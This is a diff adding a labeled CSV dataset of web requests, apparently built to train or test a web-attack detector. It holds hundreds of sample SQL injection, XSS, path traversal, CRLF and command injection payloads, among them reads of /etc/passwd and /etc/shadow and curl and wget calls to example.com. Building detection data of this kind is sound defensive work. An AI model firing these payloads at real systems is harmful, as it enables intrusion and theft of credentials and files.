@@ -1,0 +1,267 @@
+text,label,category
+; hostname /contact post,1,command_injection
+/settings get,0,normal
+../../../../etc/issue /events get,1,path_traversal
+|| cat /etc/hosts /api/users/105 put,1,command_injection
+2026-01-01 2026-12-31 /transactions get,0,normal
+..\..\..\windows\system.ini /api/orders/205 get,1,path_traversal
+/api/login post,0,normal
+' or 1=1 limit 1 -- /products get,1,sqli
+') or ('1'='1 /products get,1,sqli
+<select onfocus=alert(1) autofocus> /employees get,1,xss
+/api/settings get,0,normal
+/api/contact post,0,normal
+| cat /etc/hosts /login post,1,command_injection
+"/?
+set-cookie:crlf=injection /search get",1,crlf
+${home} /courses get,1,command_injection
+<script>alert(1)</script> /api/users/105 put,1,xss
+""" or 1=1 -- /api/orders/205 get",1,sqli
+../../etc/hosts /home get,1,path_traversal
+"/
+content-type:text/html /orders get",1,crlf
+"/#
+set-cookie:crlf=injection /home get",1,crlf
+<img src=x onerror=alert(1)> /transactions get,1,xss
+' or 'a'='a /api/reports get,1,sqli
+<body onload=alert(1)> /home get,1,xss
+; pwd /api/health get,1,command_injection
+../../etc/passwd /api/categories get,1,path_traversal
+; cat /etc/passwd /api/public/info get,1,command_injection
+25 /api/comments get,0,normal
+' and sleep(5)-- /api/products/101 get,1,sqli
+"' and updatexml(1,concat(0x7e,database()),1) -- /profile post",1,sqli
+' or 1=1# /api/cart post,1,sqli
+../../../ /api/register post,1,path_traversal
+| cat /etc/hosts /api/wishlist/items/205 delete,1,command_injection
+<textarea onfocus=alert(1) autofocus></textarea> /products get,1,xss
+wireless headphones /search get,0,normal
+/api/orders post,0,normal
+5 /api/reviews get,0,normal
+"<iframe src=""javascript:alert(1)""></iframe> /api/products get",1,xss
+mobile /search get,0,normal
+; sleep 5 /products get,1,command_injection
+../../etc/hosts /api/users get,1,path_traversal
+true /api/notifications get,0,normal
+| whoami /api/reviews get,1,command_injection
+; ping -c 1 example.com /api/subscribe post,1,command_injection
+&& whoami /files get,1,command_injection
+' union select null -- /dashboard get,1,sqli
+<script>alert(1)</script> /api/profile put,1,xss
+../../proc/self/environ /help get,1,path_traversal
+../../var/log/system.log /settings get,1,path_traversal
+books 2 /products get,0,normal
+pdf /files get,0,normal
+<input onmouseover=alert(1)> /search get,1,xss
+101 /api/reviews get,0,normal
+/api/products/101 get,0,normal
+<script>alert(1)</script> /search get,1,xss
+1' and '1'='1 /cart get,1,sqli
+../etc/passwd /search get,1,path_traversal
+10 0 /api/orders get,0,normal
+../../../../etc/os-release /weather get,1,path_traversal
+' or 1=1 limit 1 offset 0 -- /api/public/info get,1,sqli
+' or (select count(*) from users)>0 -- /api/preferences post,1,sqli
+' union select table_name from information_schema.tables -- /login post,1,sqli
+1 and 1=1 /profile get,1,sqli
+`id` /api/cart/items/101 delete,1,command_injection
+20 /api/users get,0,normal
+"' union select 1,2,3 -- /help get",1,sqli
+"<a href=""javascript:alert(1)"">click</a> /api/users get",1,xss
+2 /blog get,0,normal
+; echo test /api/notifications get,1,command_injection
+"<form action=""javascript:alert(1)""><input type=submit></form> /favicon.ico get",1,xss
+' and exists(select 1 from users) -- /students get,1,sqli
+/api/feedback post,0,normal
+"/
+set-cookie:crlf=injection/
+location:https://example.com /profile get",1,crlf
+"/
+set-cookie:crlf=injection /api/profile post",1,crlf
+"/
+set-cookie:crlf=injection /contact get",1,crlf
+true /api/products get,0,normal
+/search post,0,normal
+| whoami /api/preferences post,1,command_injection
+| sleep 5 /account get,1,command_injection
+; id /home get,1,command_injection
+<script>alert(1)</script> /api/feedback post,1,xss
+&& cat /etc/hosts /api/preferences post,1,command_injection
+../../../windows/system.ini /orders get,1,path_traversal
+/help get,0,normal
+' or 1=1 -- /register get,1,sqli
+' and 1=(select 1) -- /api/feedback post,1,sqli
+1; select sleep(5) -- /api/products post,1,sqli
+100 5000 /products get,0,normal
+admin' -- /products get,1,sqli
+"/
+set-cookie:crlf=injection /api/messages get",1,crlf
+/checkout get,0,normal
+<svg><a><animate attributename=href values=javascript:alert(1) /><text>click</text></a></svg> /search post,1,xss
+&& echo $home /products get,1,command_injection
+it /courses get,0,normal
+"') union select null,null-- /api/version get",1,sqli
+../../../etc/hosts /login get,1,path_traversal
+"<img src=x onerror=""alert(1)""> /api/orders get",1,xss
+/api/preferences post,0,normal
+<details open ontoggle=alert(1)> /profile get,1,xss
+/var/log/auth.log /dashboard get,1,path_traversal
+computer-science /courses get,0,normal
+..��..��etc��passwd /api/settings get,1,path_traversal
+/api/products post,0,normal
+....//....//etc/passwd /contact get,1,path_traversal
+/etc/shadow /checkout get,1,path_traversal
+"<link rel=stylesheet href=""javascript:alert(1)""> /api/comments get",1,xss
+/etc/passwd /cart get,1,path_traversal
+<script>alert('xss')</script> /api/logout post,1,xss
+/api/version get,0,normal
+; date /register post,1,command_injection
+technology /news get,0,normal
+' or '1'='1' -- /home get,1,sqli
+chennai /weather get,0,normal
+<audio autoplay oncanplay=alert(1)> /courses get,1,xss
+' or exists(select * from accounts) -- /employees get,1,sqli
+../etc/passwd /about get,1,path_traversal
+<img/src=x/onerror=alert(1)> /api/cart/items/105 delete,1,xss
+<svg onload=alert(1)> /api/orders post,1,xss
+../../etc/passwd /products get,1,path_traversal
+../../../../var/log/nginx/access.log /api/cart post,1,path_traversal
+' or 'a'='a /contact get,1,sqli
+' or '1'='1' # /login get,1,sqli
+../../../../etc/shadow /register get,1,path_traversal
+"' union all select null,null -- /login post",1,sqli
+"/
+cache-control:no-cache /dashboard get",1,crlf
+../../etc/passwd /api/profile post,1,path_traversal
+/ get,0,normal
+"/
+x-test:injected /register post",1,crlf
+`whoami` /api/bookings get,1,command_injection
+../../../../root/.bash_history /api/orders post,1,path_traversal
+/api/settings patch,0,normal
+"<object data=""javascript:alert(1)""></object> /assets/css/style.css get",1,xss
+; printenv /reports get,1,command_injection
+"/#
+set-cookie:crlf=injection / get",1,crlf
+'; select sleep(5)-- /api/categories get,1,sqli
+"<a href=""javascript:alert(1)"">click</a> /api/preferences post",1,xss
+$(hostname) /api/login post,1,command_injection
+price /products get,0,normal
+<img src=x onerror=prompt(1)> /api/products get,1,xss
+; uname -a /api/version get,1,command_injection
+test && id /api/products get,1,command_injection
+/assets/css/style.css get,0,normal
+/api/cart/items/101 delete,0,normal
+/about get,0,normal
+&& echo test /profile get,1,command_injection
+; date /favicon.ico get,1,command_injection
+<button onclick=alert(1)>click</button> /users/105 get,1,xss
+/cart/add post,0,normal
+1' order by 3-- /events get,1,sqli
+"/
+set-cookie:admin=true /help get",1,crlf
+<style>@import 'javascript:alert(1)';</style> /api/messages get,1,xss
+/api/register post,0,normal
+/api/profile put,0,normal
+"/
+set-cookie:crlf=injection /register get",1,crlf
+../../../../home/user/.profile /api/contact post,1,path_traversal
+../../var/log /api/products/101 get,1,path_traversal
+hello | uname /api/users get,1,command_injection
+"/#set-cookie:crlf=injection /login get",1,crlf
+admin' # /products get,1,sqli
+/checkout post,0,normal
+10 /api/messages get,0,normal
+; curl https://example.com /transactions get,1,command_injection
+$(date) /api/users post,1,command_injection
+127.0.0.1 | hostname /api/reviews get,1,command_injection
+"1' union select null,null,null-- /api/health get",1,sqli
+/profile get,0,normal
+' union select column_name from information_schema.columns -- /search post,1,sqli
+"1 union select database(),user(),version() -- /register post",1,sqli
+"/
+x-test:injected /profile get",1,crlf
+<video><source onerror=alert(1)> /settings get,1,xss
+"/
+set-cookie:crlf=injection /about get",1,crlf
+&& id /products get,1,command_injection
+1' and '1'='2 /checkout get,1,sqli
+&& whoami /api/products get,1,command_injection
+`hostname` /api/products post,1,command_injection
+"/%
+0aset-cookie:crlf=injection /api/comments get",1,crlf
+/register get,0,normal
+$(hostname) /assets/css/style.css get,1,command_injection
+electronics /products get,0,normal
+"' and substring(version(),1,1)='5' -- /files get",1,sqli
+/api/users post,0,normal
+; printenv /search post,1,command_injection
+<svg><script>alert(1)</script></svg> /api/bookings get,1,xss
+1' group by 1-- /weather get,1,sqli
+/api/notifications get,0,normal
+<script>alert(document.cookie)</script> /products get,1,xss
+coimbatore /events get,0,normal
+..;/..;/etc/passwd /api/login post,1,path_traversal
+../../../etc/passwd /api/search post,1,path_traversal
+/dashboard get,0,normal
+..////..////etc/passwd /blog get,1,path_traversal
+& whoami /api/feedback post,1,command_injection
+; uname -a /search get,1,command_injection
+/api/categories get,0,normal
+/favicon.ico get,0,normal
+/api/payment post,0,normal
+`hostname` /assets/images/logo.png get,1,command_injection
+....//....//....//etc/passwd /news get,1,path_traversal
+phone 5000 20000 /products get,0,normal
+1; select * from users -- /api/status get,1,sqli
+<svg/onload=alert(1)> /api/settings patch,1,xss
+security /account get,0,normal
+"/
+x-test:injected /cart get",1,crlf
+"<base href=""javascript:alert(1)//""> /api/payment post",1,xss
+&& echo test /api/cart/items/105 delete,1,command_injection
+/api/public/info get,0,normal
+; ls /students get,1,command_injection
+<script>alert(1)</script> /api/subscribe post,1,xss
+/profile post,0,normal
+../../app/config/secrets.yml /login post,1,path_traversal
+"' union select username,password from users -- /settings get",1,sqli
+7 /students get,0,normal
+true /api/users get,0,normal
+<scr<script>ipt>alert(1)</scr</script>ipt> /api/login post,1,xss
+....\/....\/etc/passwd /checkout post,1,path_traversal
+"/
+x-forwarded-for:127.0.0.1 /cart/add post",1,crlf
+/..;/..;/etc/passwd /api/reports get,1,path_traversal
+../../../../etc/passwd / get,1,path_traversal
+<img src=x onerror=confirm(1)> /api/users get,1,xss
+"' and extractvalue(1,concat(0x7e,version())) -- /contact post",1,sqli
+..\..\windows\win.ini /search get,1,path_traversal
+privacy /settings get,0,normal
+jpg /images get,0,normal
+/api/profile post,0,normal
+<script>alert(1)</script> /api/users post,1,xss
+/contact get,0,normal
+/products get,0,normal
+<div onmouseover=alert(1)>test</div> /orders get,1,xss
+/assets/images/logo.png get,0,normal
+wireless mouse /search get,0,normal
+../../../../etc/hostname /api/search post,1,path_traversal
+"/set-cookie:crlf=injection /api/search post",1,crlf
+102 /profile get,0,normal
+"/
+x-test:injected /contact post",1,crlf
+/cart get,0,normal
+'; waitfor delay '0:0:5' -- /api/search post,1,sqli
+../../../../usr/local/etc/passwd /courses get,1,path_traversal
+/api/users get,0,normal
+""" or """"="" /search get",1,sqli
+1 /products get,0,normal
+<script>confirm(1)</script> /api/users/102 put,1,xss
+"//..
+set-cookie:crlf=injection /products get",1,crlf
+<marquee onstart=alert(1)> /register post,1,xss
+price asc /api/products get,0,normal
+"/
+content-length:0 /checkout post",1,crlf
+; wget https://example.com/file /api/orders get,1,command_injection
